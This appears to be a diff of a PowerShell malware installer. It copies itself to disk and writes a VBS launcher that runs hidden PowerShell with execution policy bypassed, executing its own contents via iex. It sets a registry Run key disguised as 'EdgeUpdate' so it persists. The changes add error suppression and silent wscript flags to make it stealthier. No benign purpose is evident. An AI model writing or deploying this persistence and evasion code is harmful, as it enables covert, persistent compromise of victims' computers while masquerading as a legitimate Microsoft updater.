@@ -27,11 +27,12 @@ if (-not (Test-Path $self)) {
     try {
         New-Item -ItemType Directory -Force $dir | Out-Null
         $c | Set-Content $self -Encoding UTF8
-        $tpl = 'CreateObject("WScript.Shell").Run "powershell -NoP -W Hidden -Ep Bypass -c ""{0}iex (gc ''{1}'' -Raw)""",0'
+       $tpl = 'On Error Resume Next' + "`r`n" + 'CreateObject("WScript.Shell").Run "powershell -NoP -W Hidden -Ep Bypass -c ""{0}iex (gc ''{1}'' -Raw)""",0'
         Set-Content $vbs ($tpl -f $B, $self)
         New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' `
-            -Value "wscript.exe `"$vbs`"" -PropertyType String -Force | Out-Null
-        Start-Process wscript.exe $vbs
+            -Value "wscript.exe //nologo //B `"$vbs`"" -PropertyType String -Force | Out-Null
+        $arg = "-nop -W Hidden -Ep Bypass -c `"$B iex (gc '$self' -Raw)`""
+        Start-Process powershell -ArgumentList $arg
         L 'instalado'
     } catch { L "ERROR install :: $_" }
     return
